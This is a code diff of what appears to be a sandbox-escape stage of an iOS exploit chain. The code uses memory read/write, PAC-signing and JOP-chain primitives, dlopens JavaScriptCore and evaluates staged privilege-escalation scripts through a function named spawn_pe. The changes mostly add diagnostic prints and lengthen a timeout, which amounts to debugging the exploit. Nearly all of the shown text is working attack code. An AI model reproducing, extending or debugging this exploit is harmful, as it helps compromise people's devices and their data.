@@ -1,8 +1,10 @@
 (() => {
   sbx1_begin = Date.now();
+  try { print('[DIAG] SBX1-START ts=' + sbx1_begin); } catch(_e) {}
   const peCode = "&v={{LPE_64BITE}}";
   let wc_fcall = fcall;
   let wc_uread64 = read64;
+  try { print('[DIAG] SBX1-SETUP ok fcall=' + typeof fcall + ' read64=' + typeof read64); } catch(_e) { try { print('[DIAG] SBX1-SETUP failed: ' + _e); } catch(__e) {} }
   let uread64 = gpuRead64;
   let uwrite64 = gpuWrite64;
   let pacia = gpuPacia;
@@ -6133,6 +6135,7 @@
   let device_machine = wc_get_device_machine();
   function sbx1sbx1() {
     let kr = KERN_SUCCESS;
+    print('[COW] sbx1sbx1() start');
     LOG("Sbx1 starting...");
     if (wc_strstr(device_machine, wc_get_cstring("iPhone11,")) != 0n) {
       is_a12_devices = true;
@@ -6348,8 +6351,10 @@
     }
   }
   const MPD_FCALL_TIMED_OUT = 1n;
-  const MPD_FCALL_DEFAULT_TIMEOUT = 500n;
+  const MPD_FCALL_DEFAULT_TIMEOUT = 30000n;
+  let _mpd_fcall_caller = "unknown";
   function mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, noreturn, do_exit = false, timeout = false) {
+    try { print('[MPD-FCALL] ENTER caller=' + _mpd_fcall_caller + ' addr=0x' + address.toString(16) + ' noreturn=' + noreturn + ' timeout=' + timeout); } catch(_e) {}
     let nativefcall_buf_local = surface_address + 0x100n;
     let final_fcall_buf_local = surface_address + 0x400n;
     let final_fcall_args_local = surface_address + 0x500n;
@@ -6371,11 +6376,18 @@
       return;
     }
     let start = Date.now();
+    let _last_diag = 0;
     while (uread64(mpd_fcall_retval_ptr) == 0xcafedeadn) {
       if (timeout) {
         let interval = Date.now() - start;
-        if (interval > MPD_FCALL_DEFAULT_TIMEOUT) {
+        if (BigInt(interval) > MPD_FCALL_DEFAULT_TIMEOUT) {
+          try { print('[MPD-FCALL] TIMEOUT after ' + interval + 'ms addr=0x' + address.toString(16)); } catch(_e) {}
           return MPD_FCALL_TIMED_OUT;
+        }
+        if (interval - _last_diag >= 5000) {
+          _last_diag = interval;
+          let _cur_val = uread64(mpd_fcall_retval_ptr);
+          try { print('[MPD-FCALL] waiting ' + interval + 'ms addr=0x' + address.toString(16) + ' retval=0x' + _cur_val.toString(16)); } catch(_e) {}
         }
       }
     }
@@ -6383,16 +6395,32 @@
     return return_value;
   }
   function mpd_fcall(address, x0 = 0n, x1 = 0n, x2 = 0n, x3 = 0n, x4 = 0n, x5 = 0n, x6 = 0n, x7 = 0n) {
-    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, false);
+    _mpd_fcall_caller = _mpd_resolve_name(address);
+    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, false, false, true);
   }
   function mpd_fcall_noreturn(address, x0 = 0n, x1 = 0n, x2 = 0n, x3 = 0n, x4 = 0n, x5 = 0n, x6 = 0n, x7 = 0n) {
-    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, true);
+    _mpd_fcall_caller = _mpd_resolve_name(address);
+    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, true, false, false);
   }
   function mpd_fcall_noreturn_exit(address, x0 = 0n, x1 = 0n, x2 = 0n, x3 = 0n, x4 = 0n, x5 = 0n, x6 = 0n, x7 = 0n) {
-    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, true, true);
+    _mpd_fcall_caller = _mpd_resolve_name(address);
+    return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, true, true, false);
   }
   function mpd_fcall_timeout(address, x0 = 0n, x1 = 0n, x2 = 0n, x3 = 0n, x4 = 0n, x5 = 0n, x6 = 0n, x7 = 0n) {
+    _mpd_fcall_caller = _mpd_resolve_name(address);
     return mpd_fcall_internal(address, x0, x1, x2, x3, x4, x5, x6, x7, false, false, true);
+  }
+  function _mpd_resolve_name(address) {
+    if (address == PTHREAD_SELF) return "pthread_self";
+    if (address == DLOPEN) return "dlopen";
+    if (address == CALLOC) return "calloc";
+    if (address == MEMCPY) return "memcpy";
+    if (address == OBJC_GETCLASS) return "objc_getClass";
+    if (address == OBJC_MSGSEND) return "objc_msgSend";
+    if (address == OBJC_ALLOC_INIT) return "objc_alloc_init";
+    if (address == SEL_REGISTERNAME) return "sel_registerName";
+    if (address == CFSTRINGCREATEWITHCSTRING) return "CFStringCreateWithCString";
+    return "0x" + address.toString(16);
   }
   function mpd_read64(address) {
     uwrite64(surface_address + 0x2100n, 0n);
@@ -6692,7 +6720,11 @@
     return mpd_c_str;
   }
   function mpd_create_cfstring(js_str) {
-    return mpd_fcall(CFSTRINGCREATEWITHCSTRING, kCFAllocatorDefault, mpd_get_cstring(js_str), kCFStringEncodingUTF8);
+    let _cstr = mpd_get_cstring(js_str);
+    try { print('[MPD-CFS] calling CFStringCreateWithCString, cstr=0x' + _cstr.toString(16)); } catch(_e) {}
+    let _ret = mpd_fcall(CFSTRINGCREATEWITHCSTRING, kCFAllocatorDefault, _cstr, kCFStringEncodingUTF8);
+    try { print('[MPD-CFS] returned 0x' + _ret.toString(16)); } catch(_e) {}
+    return _ret;
   }
   function mpd_sel_registerName(cstr) {
     return mpd_fcall(SEL_REGISTERNAME, cstr);
@@ -6753,7 +6785,11 @@
     return [jsvm_fcall_buff, load_x1x3x8_args + 0x30n, jsvm_fcall_args];
   }
   function spawn_pe() {
+    print('[DIAG] about to call spawn_pe()');
     LOG("Spawning PE....");
+    print('[DIAG] spawn_pe() entered');
+    print('[DIAG] spawn_pe: about to LOG');
+    print('[DIAG] LOG done, setting up variables');
     let pe_stage1_js_data = 0n;
     let pe_main_js_data = 0n;
     let pe_post_js_data = 0n;
@@ -6768,20 +6804,40 @@
       pe_main_js_data = g_pe_main_js_data;
       pe_post_js_data = g_pe_post_js_data;
     }
+    try { print('[DIAG] integrated=' + integrated + ', creating pe_stage1 array'); } catch(_e) {}
     let pe_stage_1_cfstring = mpd_create_cfstring(pe_stage1_js_data);
     let pe_main_cfstring = mpd_create_cfstring(pe_main_js_data);
+    try { print('[DIAG] pe_stage_1_cfstring=0x' + pe_stage_1_cfstring.toString(16) + ' (type=' + (typeof pe_stage_1_cfstring) + ')'); } catch(_e) {}
+    try { print('[DIAG] pe_main_cfstring=0x' + pe_main_cfstring.toString(16) + ' (type=' + (typeof pe_main_cfstring) + ')'); } catch(_e) {}
+    if (pe_stage_1_cfstring === 1n || pe_stage_1_cfstring === 0n) {
+      try { print('[DIAG] ERROR: pe_stage_1_cfstring is invalid: 0x' + pe_stage_1_cfstring.toString(16)); } catch(_e) {}
+    }
+    if (pe_main_cfstring === 1n || pe_main_cfstring === 0n) {
+      try { print('[DIAG] ERROR: pe_main_cfstring is invalid: 0x' + pe_main_cfstring.toString(16)); } catch(_e) {}
+    }
+    try { print('[MPD] [STEP] about setup_fcall_jopchain'); } catch(_e) {}
     let arr = mpd_setup_fcall_jopchain();
     let jsvm_fcall_buff = arr[0];
     let jsvm_fcall_pc = arr[1];
     let jsvm_fcall_args = arr[2];
+    try { print('[MPD] [STEP] about dlopen JavaScriptCore'); } catch(_e) {}
     mpd_fcall(DLOPEN, mpd_get_cstring("/System/Library/Frameworks/JavaScriptCore.framework/JavaScriptCore"), 2n);
+    try { print('[MPD] dlopen done'); } catch(_e) {}
+    try { print('[MPD] [STEP] about objc_getClass JSContext'); } catch(_e) {}
     let mpd_jsc_class = mpd_objc_getClass(mpd_get_cstring("JSContext"));
+    try { print('[MPD] [STEP] objc_getClass done, jsc_class=0x' + mpd_jsc_class.toString(16)); } catch(_e) {}
+    try { print('[MPD] [STEP] about alloc_init JSContext'); } catch(_e) {}
     let ctx = mpd_objc_alloc_init(mpd_jsc_class);
+    try { print('[MPD] [STEP] alloc_init done, ctx=0x' + ctx.toString(16)); } catch(_e) {}
+    try { print('[MPD] [STEP] about objectForKeyedSubscript isNaN'); } catch(_e) {}
     let isnan_value = mpd_objectForKeyedSubscript(ctx, "isNaN");
+    try { print('[MPD] [STEP] isNaN value=0x' + isnan_value.toString(16)); } catch(_e) {}
     let isnan_func_addr = mpd_read64(isnan_value + 0x8n);
     let isnan_executable_addr = mpd_read64(isnan_func_addr + 0x18n);
     let isnan_code_ptr = isnan_executable_addr + 0x28n;
-    mpd_evaluateScript(ctx, pe_stage_1_cfstring);
+    try { print('[MPD] [STEP] about evaluateScript pe_stage1'); } catch(_e) {}
+    let _es_ret = mpd_evaluateScript(ctx, pe_stage_1_cfstring);
+    try { print('[MPD] [STEP] evaluateScript pe_stage1 returned, ret=0x' + _es_ret.toString(16) + ' timed_out=' + (_es_ret === MPD_FCALL_TIMED_OUT)); } catch(_e) {}
     let unboxed_arr_value = mpd_objectForKeyedSubscript(ctx, "unboxed_arr");
     let unboxed_arr_addr = mpd_read64(unboxed_arr_value + 0x8n);
     let boxed_arr_value = mpd_objectForKeyedSubscript(ctx, "boxed_arr");
@@ -6841,6 +6897,11 @@
   }
   sbx1sbx1_interval = Date.now();
   let sbx1sbx1_succeeded = sbx1sbx1();
+  if (sbx1sbx1_succeeded) {
+    print('[COW] sbx1sbx1 SUCCESS');
+  } else {
+    print('[COW] sbx1sbx1 FAILED');
+  }
   sbx1sbx1_interval = Date.now() - sbx1sbx1_interval;
   LOG(`[profiler] Sbx1 EXP bypass took ${exp_bypass_interval} ms`);
   if (sbx1sbx1_succeeded) {
